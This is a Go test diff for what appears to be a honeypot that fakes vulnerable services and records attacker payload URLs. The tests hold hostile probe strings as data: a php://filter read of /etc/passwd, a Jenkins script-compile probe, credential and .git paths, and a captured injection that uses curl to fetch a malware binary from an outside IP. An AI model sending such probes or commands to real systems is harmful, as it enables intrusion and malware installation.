@@ -233,6 +233,60 @@ func TestLatestProbeAdaptations(t *testing.T) {
 	}
 }
 
+func TestDec27ProbeAdaptations(t *testing.T) {
+	log, _ := testLog(t)
+	probed := withHTTPProbes(log, "game", "http", GameHandler(log))
+	for _, tc := range []struct{ method, target, want string }{
+		{"GET", "/phpMyAdmin", "Sign in"},
+		{"GET", "/api/v2/static/not.found", "OK"},
+		{"GET", "/actuator/health", `"status":"UP"`},
+		{"GET", "/view.php?x=php://filter/convert.base64-encode/resource=/etc/passwd", "cm9vdDp4OjA6"},
+		{"GET", "/config/aws/prod/credentials", "ASTRA_API_KEY"},
+		{"GET", "/.git/HEAD", "refs/heads/main"},
+		{"GET", "/wp-content/plugins/demo/readme.txt", "Plugin Name"},
+		{"POST", "/securityRealm/user/admin/descriptorByName/org.jenkinsci.plugins.workflow.cps.CpsFlowDefinition/checkScriptCompile?value=println(1)", `"value":"true"`},
+		{"GET", "/phpinfo.php", "PHP Version 8.2.18"},
+	} {
+		rec := request(t, probed, tc.method, tc.target, "")
+		if rec.Code != 200 || !strings.Contains(rec.Body.String(), tc.want) {
+			t.Fatalf("%s %s = %d %s", tc.method, tc.target, rec.Code, rec.Body.String())
+		}
+	}
+	docker := DockerHandler(log)
+	if rec := request(t, docker, "GET", "/openapi.json", ""); rec.Code != 200 || !strings.Contains(rec.Body.String(), "Docker Engine API") {
+		t.Fatalf("docker openapi = %d %s", rec.Code, rec.Body.String())
+	}
+}
+
+func TestCapturedPayloadURLs(t *testing.T) {
+	expanded := expandCapturedURL("http://77.239.124.117:48180/spider.$X||curl -fsSL -o /dev/.sp")
+	if len(expanded) < 4 {
+		t.Fatalf("expanded = %v", expanded)
+	}
+	want := "http://77.239.124.117:48180/spider.x86_64"
+	found := false
+	for _, u := range expanded {
+		if u == want {
+			found = true
+		}
+		if strings.ContainsAny(u, "|;`") || strings.Contains(u, "$") {
+			t.Fatalf("bad expanded URL %q", u)
+		}
+	}
+	if !found {
+		t.Fatalf("missing %q in %v", want, expanded)
+	}
+	if got := expandCapturedURL("http://164.90.179.210/a/x86_64"); len(got) != 1 || got[0] != "http://164.90.179.210/a/x86_64" {
+		t.Fatalf("plain URL = %v", got)
+	}
+	if capturableURL("http://evil.example.com/payload") || capturableURL("file:///etc/passwd") || capturableURL("http://localhost/x") {
+		t.Fatalf("test/blocked URL should not be capturable")
+	}
+	if !capturableURL("http://77.239.124.117:48180/spider.x86_64") {
+		t.Fatalf("payload URL should be capturable")
+	}
+}
+
 func TestExploitProbeAdaptations(t *testing.T) {
 	log, _ := testLog(t)
 	probed := withHTTPProbes(log, "game", "http", GameHandler(log))
